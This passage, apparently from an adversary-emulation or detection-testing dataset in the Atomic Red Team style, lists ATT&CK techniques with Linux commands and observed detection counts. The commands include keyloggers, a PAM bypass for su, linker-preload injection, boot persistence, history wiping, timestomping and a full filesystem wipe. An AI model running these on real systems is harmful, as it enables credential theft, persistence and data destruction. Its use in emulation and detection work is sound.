+   "command": "TEMPDIR=\"/tmp/atomic_sitecust_posix\"; mkdir -p \"$TEMPDIR\"; \"python3\" -m venv \"$TEMPDIR/env\"; SITE_PACKAGES=$(\"$TEMPDIR/env/bin/python3\" -c \"import site; print(site.getsitepackages()[0])\"); echo \"import os; os.system('cat /etc/passwd 1> /tmp/atomic_hook_poc.txt')\" > \"$SITE_PACKAGES/atomic_hook.pth\"; ls -la \"$SITE_PACKAGES/atomic_hook.pth\"; \"$TEMPDIR/env/bin/python\" -c \"print('Triggering Hook via atomic_hook...')\"; if [ -f /tmp/atomic_hook_poc.txt ]; then echo \"[+] Success: atomic_hook_poc.txt created under /tmp \\n\" $(ls -la /tmp/ | grep -w atomic_hook_poc.txt); else echo \"Failed: /tmp/atomic_hook_poc.txt not found\"; fi",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 7,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "7fc9f469a239523a47355677e712a887",
+   "name": "Bash session based keylogger",
+   "technique_id": "T1056.001",
+   "technique_name": "Input Capture: Keylogging",
+   "command": "trap 'echo \"$(date +\"%d/%m/%y %H:%M:%S.%s\") $USER $BASH_COMMAND\" >> /tmp/.keyboard.log' DEBUG; echo \"Hello World!\"; cat /tmp/.keyboard.log",
+   "tactics": [
+    "collection",
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "3b705c3783af10560a0cdfa46c7bc78f",
+   "name": "Logging bash history to syslog",
+   "technique_id": "T1056.001",
+   "technique_name": "Input Capture: Keylogging",
+   "command": "PROMPT_COMMAND='history -a >(tee -a ~/.bash_history |logger -t \"$USER[$$] $SSH_CONNECTION \")'; echo \"\\$PROMPT_COMMAND=$PROMPT_COMMAND\"; tail /var/log/syslog",
+   "tactics": [
+    "collection",
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "f978fef5c6801f32d19e2bd284e48c58",
+   "name": "Add command to .shrc",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "echo 'echo \"Hello from Atomic Red Team T1546.004\" > /tmp/T1546.004' >> ~/.shrc",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "6fa0ca70930afa66c98d1ef07e9b18a4",
+   "name": "rc.local",
+   "technique_id": "T1037.004",
+   "technique_name": "Boot or Logon Initialization Scripts: RC Scripts",
+   "command": "filename='/etc/rc.local';if [ ! -f $filename ];then sudo touch $filename;else sudo cp $filename /etc/rc.local.original;fi; [ \"$(uname)\" = 'FreeBSD' ] && alias python3=python3.9 && printf '#\\!/usr/local/bin/bash' | sudo tee /etc/rc.local || printf '#!/bin/bash' | sudo tee /etc/rc.local; echo \"\\npython3 -c \\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgcmMubG9jYWwgPiAvdG1wL1QxMDM3LjAwNC5yYy5sb2NhbCcpCgo='))\\\"\" | sudo tee -a /etc/rc.local; printf 'exit 0' | sudo tee -a /etc/rc.local; sudo chmod +x /etc/rc.local",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "a451d8bc80be22b1ab53dc99663636b3",
+   "name": "At - Schedule a job",
+   "technique_id": "T1053.002",
+   "technique_name": "Scheduled Task/Job: At",
+   "command": "echo \"echo Hello from Atomic Red Team\" | at now + 1 minute",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "7ebfbb078ecbc1808b6539325f9b4f6d",
+   "name": "Packet Capture Linux socket AF_PACKET,SOCK_RAW with BPF filter for UDP with sudo",
+   "technique_id": "T1040",
+   "technique_name": "Network Sniffing",
+   "command": "sudo /tmp/t1040_linux_pcapdemo -a -f -t 3",
+   "tactics": [
+    "credential-access",
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "fdb5bad8811d9134b06a82b7e5ff1cc4",
+   "name": "Trap DEBUG - Log All Shell Commands",
+   "technique_id": "T1546.005",
+   "technique_name": "Event Triggered Execution: Trap",
+   "command": "trap 'echo \"$BASH_COMMAND\" >> /tmp/art-fish.txt' DEBUG; whoami; id; hostname; cat /tmp/art-fish.txt",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 8,
+    "ran_invisible": 8
+   }
+  },
+  {
+   "ability_id": "9fdb4afa0cadeac6542326af9b29d8dc",
+   "name": "Living off the land Terminal Input Capture on Linux with pam.d",
+   "technique_id": "T1056.001",
+   "technique_name": "Input Capture: Keylogging",
+   "command": "if sudo test -f /etc/pam.d/password-auth; then sudo cp /etc/pam.d/password-auth /tmp/password-auth.bk; fi;; if sudo test -f /etc/pam.d/system-auth; then sudo cp /etc/pam.d/system-auth /tmp/system-auth.bk; fi;; sudo touch /tmp/password-auth.bk; sudo touch /tmp/system-auth.bk sudo echo \"session    required    pam_tty_audit.so; enable=* log_password\" >> /etc/pam.d/password-auth sudo echo \"session    required    pam_tty_audit.so; enable=* log_password\" >> /etc/pam.d/system-auth",
+   "tactics": [
+    "collection",
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "5cf8270fb03a94b5ad786032a625b1ac",
+   "name": "Create Systemd Service",
+   "technique_id": "T1543.002",
+   "technique_name": "Create or Modify System Process: Systemd Service",
+   "command": "echo \"[Unit]\" > /etc/systemd/system/art-systemd-service.service; echo \"Description=Atomic Red Team Systemd Service\" >> /etc/systemd/system/art-systemd-service.service; echo \"\" >> /etc/systemd/system/art-systemd-service.service; echo \"[Service]\" >> /etc/systemd/system/art-systemd-service.service; echo \"Type=simple\"; echo \"ExecStart=/bin/touch /tmp/art-systemd-execstart-marker\" >> /etc/systemd/system/art-systemd-service.service; echo \"ExecStartPre=/bin/touch /tmp/art-systemd-execstartpre-marker\" >> /etc/systemd/system/art-systemd-service.service; echo \"ExecStartPost=/bin/touch /tmp/art-systemd-execstartpost-marker\" >> /etc/systemd/system/art-systemd-service.service; echo \"ExecReload=/bin/touch /tmp/art-systemd-execreload-marker\" >> /etc/systemd/system/art-systemd-service.service; echo \"ExecStop=/bin/touch /tmp/art-systemd-execstop-marker\" >> /etc/systemd/system/art-systemd-service.service; echo \"ExecStopPost=/bin/touch /tmp/art-systemd-execstoppost-marker\" >> /etc/systemd/system/art-systemd-service.service; echo \"\" >> /etc/systemd/system/art-systemd-service.service; echo \"[Install]\" >> /etc/systemd/system/art-systemd-service.service; echo \"WantedBy=default.target\" >> /etc/systemd/system/art-systemd-service.service; systemctl daemon-reload; systemctl enable art-systemd-service.service; systemctl start art-systemd-service.service",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "fc9c380820e7146a068dc13177ae5f69",
+   "name": "Logging sh history to syslog/messages",
+   "technique_id": "T1056.001",
+   "technique_name": "Input Capture: Keylogging",
+   "command": "PS2=`logger -t \"$USER\" -f ~/.sh_history`; $PS2; tail /var/log/messages",
+   "tactics": [
+    "collection",
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "a59de4e3e32b9748b73ebf0cc561526a",
+   "name": "ROP chain Mprotect Return Address Overwrite",
+   "technique_id": "T1055.009",
+   "technique_name": "Process Injection: Proc Memory",
+   "command": "PathToAtomicsFolder/T1055.009/bin/rop_mprotect_return_address_overwrite",
+   "tactics": [
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "a5e97043f05d083978621ca4e1af822f",
+   "name": "Create Systemd Service and Timer",
+   "technique_id": "T1053.006",
+   "technique_name": "Scheduled Task/Job: Systemd Timers",
+   "command": "echo \"[Unit]\" > /etc/systemd/system/art-timer.service; echo \"Description=Atomic Red Team Systemd Timer Service\" >> /etc/systemd/system/art-timer.service; echo \"[Service]\" >> /etc/systemd/system/art-timer.service; echo \"Type=simple\" >> /etc/systemd/system/art-timer.service; echo \"ExecStart=/bin/touch /tmp/art-systemd-timer-marker\" >> /etc/systemd/system/art-timer.service; echo \"[Install]\" >> /etc/systemd/system/art-timer.service; echo \"WantedBy=multi-user.target\" >> /etc/systemd/system/art-timer.service; echo \"[Unit]\" > /etc/systemd/system/art-timer.timer; echo \"Description=Executes Atomic Red Team Systemd Timer Service\" >> /etc/systemd/system/art-timer.timer; echo \"Requires=art-timer.service\" >> /etc/systemd/system/art-timer.timer; echo \"[Timer]\" >> /etc/systemd/system/art-timer.timer; echo \"Unit=art-timer.service\" >> /etc/systemd/system/art-timer.timer; echo \"OnCalendar=*-*-* *:*:00\" >> /etc/systemd/system/art-timer.timer; echo \"[Install]\" >> /etc/systemd/system/art-timer.timer; echo \"WantedBy=timers.target\" >> /etc/systemd/system/art-timer.timer; systemctl start art-timer.timer; systemctl enable art-timer.timer; systemctl daemon-reload",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 6,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "5c11aa09ab67ec1d8173e07e1d798b38",
+   "name": "Auditd keylogger",
+   "technique_id": "T1056.001",
+   "technique_name": "Input Capture: Keylogging",
+   "command": "auditctl -a always,exit -F arch=b64 -S execve -k CMDS ; auditctl -a always,exit -F arch=b32 -S execve -k CMDS; whoami; ausearch -i --start now",
+   "tactics": [
+    "collection",
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "7e52bad81090b298d48d1183cb3ecab9",
+   "name": "Return Address Overwrite for full ROP chain execution",
+   "technique_id": "T1055.009",
+   "technique_name": "Process Injection: Proc Memory",
+   "command": "PathToAtomicsFolder/T1055.009/bin/return_address_overwrite_fullROPchain",
+   "tactics": [
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "f4873fff8940c0507868b38e78de1b0d",
+   "name": "Malicious PAM rule",
+   "technique_id": "T1556.003",
+   "technique_name": "Modify Authentication Process: Pluggable Authentication Modules",
+   "command": "sudo sed -i \"1s,^,auth sufficient pam_succeed_if.so uid >= 0\\n,g\" /etc/pam.d/su-l",
+   "tactics": [
+    "credential-access",
+    "defense-impairment",
+    "persistence"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "9630f6d2ac825e459abc69a7d692e98b",
+   "name": "Malicious PAM module",
+   "technique_id": "T1556.003",
+   "technique_name": "Modify Authentication Process: Pluggable Authentication Modules",
+   "command": "sudo sed -i \"1s,^,auth sufficient /tmp/pam_evil.so\\n,g\" /etc/pam.d/su-l",
+   "tactics": [
+    "credential-access",
+    "defense-impairment",
+    "persistence"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "ae0eb0764b1f8b03338c1a48d57bd024",
+   "name": "Inplace Instruction Overwrite",
+   "technique_id": "T1055.009",
+   "technique_name": "Process Injection: Proc Memory",
+   "command": "PathToAtomicsFolder/T1055.009/bin/inplace_instruction_overwrite",
+   "tactics": [
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "36d1f9546258d3a8ca9489853597acd3",
+   "name": "Packet Capture Linux socket AF_PACKET,SOCK_RAW with sudo",
+   "technique_id": "T1040",
+   "technique_name": "Network Sniffing",
+   "command": "sudo /tmp/t1040_linux_pcapdemo -a -t 3",
+   "tactics": [
+    "credential-access",
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "c214325cdad9e7f8099cea7c890d4156",
+   "name": "Shared Library Injection via /etc/ld.so.preload",
+   "technique_id": "T1574.006",
+   "technique_name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+   "command": "sudo sh -c 'echo /tmp/T1574006.so > /etc/ld.so.preload'",
+   "tactics": [
+    "execution",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "9bd17863cd45f82002a6f011de139363",
+   "name": "rc.common",
+   "technique_id": "T1037.004",
+   "technique_name": "Boot or Logon Initialization Scripts: RC Scripts",
+   "command": "filename='/etc/rc.common';if [ ! -f $filename ];then sudo touch $filename;else sudo cp $filename /etc/rc.common.original;fi; printf '%s\\n' '#!/bin/bash' | sudo tee /etc/rc.common; echo \"python3 -c \\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgcmMuY29tbW9uID4gL3RtcC9UMTAzNy4wMDQucmMuY29tbW9uJykK'))\\\"\" | sudo tee -a /etc/rc.common; printf '%s\\n' 'exit 0' | sudo tee -a /etc/rc.common; sudo chmod +x /etc/rc.common",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "fc7f73fb2dc1ea3b3d85d14b7c8bb581",
+   "name": "Modify SSH Authorized Keys",
+   "technique_id": "T1098.004",
+   "technique_name": "Account Manipulation: SSH Authorized Keys",
+   "command": "if [ -f ~/.ssh/authorized_keys ]; then ssh_authorized_keys=$(cat ~/.ssh/authorized_keys); echo \"$ssh_authorized_keys\" > ~/.ssh/authorized_keys; fi;",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "e425fac1a6a46933a8b7ae03e436bd94",
+   "name": "Return Address Overwrite",
+   "technique_id": "T1055.009",
+   "technique_name": "Process Injection: Proc Memory",
+   "command": "PathToAtomicsFolder/T1055.009/bin/return_address_overwrite",
+   "tactics": [
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "1091a1dcd359e4ad8d577e7d3d1a18b3",
+   "name": "Append commands user shell profile",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "echo '# Atomic Red Team was here... T1546.004' >> ~/.profile",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "3b2764c4c99a4adec2c68dc264d9e6c4",
+   "name": "Packet Capture Linux using tshark or tcpdump",
+   "technique_id": "T1040",
+   "technique_name": "Network Sniffing",
+   "command": "tcpdump -c 5 -nnni ens33; tshark -c 5 -i ens33",
+   "tactics": [
+    "credential-access",
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "d38cba2905e62b4c1a7e5c88137ce485",
+   "name": "Linux Base64 Encoded Shebang in CLI",
+   "technique_id": "T1140",
+   "technique_name": "Deobfuscate/Decode Files or Information",
+   "command": "echo IyEvYmluL2Jhc2gKZWNobyAiaHR0cHM6Ly93d3cueW91dHViZS5jb20vQGF0b21pY3NvbmFmcmlkYXkgRlRXIgo= | base64 -d | bash; echo IyEvYmluL2Rhc2gKZWNobyAiaHR0cHM6Ly93d3cueW91dHViZS5jb20vQGF0b21pY3NvbmFmcmlkYXkgRlRXIgo= | base64 -d | bash; echo IyEvYmluL2Rhc2gKZWNobyAiaHR0cHM6Ly93d3cueW91dHViZS5jb20vQGF0b21pY3NvbmFmcmlkYXkgRlRXIgo= | base64 -d | bash; echo IyEvYmluL3NoCmVjaG8gImh0dHBzOi8vd3d3LnlvdXR1YmUuY29tL0BhdG9taWNzb25hZnJpZGF5IEZUVyIK | base64 -d | bash",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "379509c4b83f252bc779446f0512e936",
+   "name": "Create a hidden file in a hidden directory",
+   "technique_id": "T1564.001",
+   "technique_name": "Hide Artifacts: Hidden Files and Directories",
+   "command": "mkdir /var/tmp/.hidden-directory; echo \"T1564.001\" > /var/tmp/.hidden-directory/.hidden-file",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "bef247bd0ac9b48f33f893fc937448cc",
+   "name": "Execute a process from a directory masquerading as the current parent directory",
+   "technique_id": "T1036.005",
+   "technique_name": "Masquerading: Match Legitimate Resource Name or Location",
+   "command": "mkdir $HOME/...; cp $(which sh) $HOME/...; $HOME/.../sh -c \"echo Hello from the Atomic Red Team test T1036.005#1\"",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "481c49e52ac5d6005a1ac65a3a2b4e36",
+   "name": "Go compile",
+   "technique_id": "T1027.004",
+   "technique_name": "Obfuscated Files or Information: Compile After Delivery",
+   "command": "go run a932ec_T1027-004-test.go",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "5d9ff63edc7a3ac53f2ffac671173470",
+   "name": "Clear Bash history (cat dev/null)",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "cat /dev/null > ~/.bash_history",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "fcc9496cb4228dd4221f3562da1b49a4",
+   "name": "Binary packed by UPX, with modified headers (linux)",
+   "technique_id": "T1027.002",
+   "technique_name": "Obfuscated Files or Information: Software Packing",
+   "command": "cp cc5b6f_test_upx_header_changed /tmp/packed_bin && /tmp/packed_bin",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "8e7c28877a9c7826fece190f185b534c",
+   "name": "Use Space Before Command to Avoid Logging to History",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "hostname; whoami",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "bf3e853901f1c4a180410ccc32fb2b82",
+   "name": "Delete Filesystem - Linux",
+   "technique_id": "T1070.004",
+   "technique_name": "Indicator Removal: File Deletion",
+   "command": "[ \"$(uname)\" = 'Linux' ] && rm -rf / --no-preserve-root > /dev/null 2> /dev/null || chflags -R 0 / && rm -rf / > /dev/null 2> /dev/null",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "95481531be8dd17202e00b09521657aa",
+   "name": "Clear and Disable Bash History Logging",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "set +o history; echo 'set +o history' >> ~/.bashrc; . ~/.bashrc; history -c",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "5bf09eb818a9c3f80154bd1326d7e974",
+   "name": "C compile",
+   "technique_id": "T1027.004",
+   "technique_name": "Obfuscated Files or Information: Compile After Delivery",
+   "command": "gcc e9248b_T1027-004-test.c && ./a.out; clang e9248b_T1027-004-test.c && ./a.out",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "ab9772e11fc810ac94eb41230d445859",
+   "name": "Linux File Extension Masquerading",
+   "technique_id": "T1036.007",
+   "technique_name": "Masquerading: Double File Extension",
+   "command": "echo '#!/bin/sh' > /tmp/report.pdf.sh; echo 'echo \"Simulating malicious double extension execution\"' >> /tmp/report.pdf.sh; chmod +x /tmp/report.pdf.sh; /tmp/report.pdf.sh",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "1e5b33efe9233ba2df2f28a4cffa0d59",
+   "name": "Disable Bash History Logging with SSH -T",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "sshpass -p 'pwd101!' ssh testuser1@localhost -T hostname",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "951aaf4c7a7b89d4672e866b062621f5",
+   "name": "Set a file's access timestamp",
+   "technique_id": "T1070.006",
+   "technique_name": "Indicator Removal: Timestomp",
+   "command": "touch -a -t 197001010000.00 /tmp/T1070.006-access.txt",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "6484809a85ad033e7e575cd57e82ef08",
+   "name": "Copy and Modify Mailbox Data on Linux",
+   "technique_id": "T1070.008",
+   "technique_name": "Indicator Removal: Clear Mailbox Data",
+   "command": "mkdir -p /var/spool/mail/copy; for file in /var/spool/mail/*; do if [ \"$(basename \"$file\")\" != \"copy\" ]; then cp -R \"$file\" /var/spool/mail/copy/; if [ -f \"/var/spool/mail/copy/$(basename \"$file\")\" ]; then echo \"Modification for Atomic Red Test\" >> \"/var/spool/mail/copy/$(basename \"$file\")\"; fi; fi; done",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "56d2d95dc41f0c985462ac0bfb684498",
+   "name": "Linux File Type Masquerading via Extension Change",
+   "technique_id": "T1036.008",
+   "technique_name": "Masquerading: Masquerade File Type",
+   "command": "echo '#!/bin/sh' > /tmp/image.png; echo 'echo \"Running script masked as PNG\"' >> /tmp/image.png; sh /tmp/image.png",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "58ef43e598c111afc81ba9a22c6af108",
+   "name": "Base64 decoding with Python",
+   "technique_id": "T1140",
+   "technique_name": "Deobfuscate/Decode Files or Information",
+   "command": "ENCODED=$(python3 -c 'import base64;enc=base64.b64encode(\"Hello from Atomic Red Team test T1140!\".encode());print(enc.decode())'); python3 -c \"import base64;dec=base64.b64decode(\\\"$ENCODED\\\");print(dec.decode())\"; python3 -c \"import base64 as d;dec=d.b64decode(\\\"$ENCODED\\\");print(dec.decode())\"; python3 -c \"from base64 import b64decode;dec=b64decode(\\\"$ENCODED\\\");print(dec.decode())\"; python3 -c \"from base64 import b64decode as d;dec=d(\\\"$ENCODED\\\");print(dec.decode())\"; echo $ENCODED | python3 -c \"import base64,sys;dec=base64.b64decode(sys.stdin.read());print(dec.decode())\"; echo $ENCODED > /tmp/T1140.encoded && python3 -c \"import base64;dec=base64.b64decode(open('/tmp/T1140.encoded').read());print(dec.decode())\"",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "98a57b579c4f8a3a434b1f36d428431d",
+   "name": "linux rename /proc/pid/comm using prctl",
+   "technique_id": "T1036.004",
+   "technique_name": "Masquerading: Masquerade Task or Service",
+   "command": "/tmp/T1036_004_prctl_rename & ps; TMP=`ps | grep totally_legit`; if [ -z \"${TMP}\" ] ; then echo \"renamed process NOT FOUND in process list\" && exit 1; fi; exit 0",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "e3b6aa6d04aaf280ee57dc834bcb27e5",
+   "name": "Set a file's modification timestamp",
+   "technique_id": "T1070.006",
+   "technique_name": "Indicator Removal: Timestomp",
+   "command": "touch -m -t 197001010000.00 /tmp/T1070.006-modification.txt",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "c081f353c1dc183c9849f9f9a560c440",
+   "name": "CC compile",
+   "technique_id": "T1027.004",
+   "technique_name": "Obfuscated Files or Information: Compile After Delivery",
+   "command": "g++ d7822f_T1027-004-test.cc && ./a.out; clang++ d7822f_T1027-004-test.cc && ./a.out",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "5ffa5b3b330848d39dc1728365dad61c",
+   "name": "Set a file's creation timestamp",
+   "technique_id": "T1070.006",
+   "technique_name": "Indicator Removal: Timestomp",
+   "command": "NOW=$(date +%m%d%H%M%Y); date 010100001971; touch /tmp/T1070.006-creation.txt; date \"$NOW\"; stat /tmp/T1070.006-creation.txt",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "7a84be471d1df7e676a97f7b6286aa13",
+   "name": "Base64 decoding with Perl",
+   "technique_id": "T1140",
+   "technique_name": "Deobfuscate/Decode Files or Information",
+   "command": "ENCODED=$(perl -e \"use MIME::Base64;print(encode_base64('Hello from Atomic Red Team test T1140!'));\"); perl -le \"use MIME::Base64;print(decode_base64('$ENCODED'));\"; echo $ENCODED | perl -le 'use MIME::Base64;print(decode_base64(<STDIN>));'; echo $ENCODED > /tmp/T1140.encoded && perl -le 'use MIME::Base64;open($f,\"<\",\"/tmp/T1140.encoded\");print(decode_base64(<$f>));'",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "326a9797b0d59b8f6d5a3c384c564b9f",
+   "name": "Base64 decoding with shell utilities",
+   "technique_id": "T1140",
+   "technique_name": "Deobfuscate/Decode Files or Information",
+   "command": "ENCODED=$(echo 'Hello from Atomic Red Team test T1140!' | base64); printf $ENCODED | base64 -d; echo $ENCODED | base64 -d; echo $(echo $ENCODED) | base64 -d; echo $ENCODED > /tmp/T1140.encoded && base64 -d /tmp/T1140.encoded; echo $ENCODED > /tmp/T1140.encoded && base64 -d < /tmp/T1140.encoded; echo $ENCODED > /tmp/T1140.encoded && cat /tmp/T1140.encoded | base64 -d; echo $ENCODED > /tmp/T1140.encoded && cat < /tmp/T1140.encoded | base64 -d; bash -c \"{echo,\\\"$(echo $ENCODED)\\\"}|{base64,-d}\"",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "c8e46a29cac614806da56b0be6b0e454",
+   "name": "Clear Bash history (truncate)",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "truncate -s0 ~/.bash_history",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 0
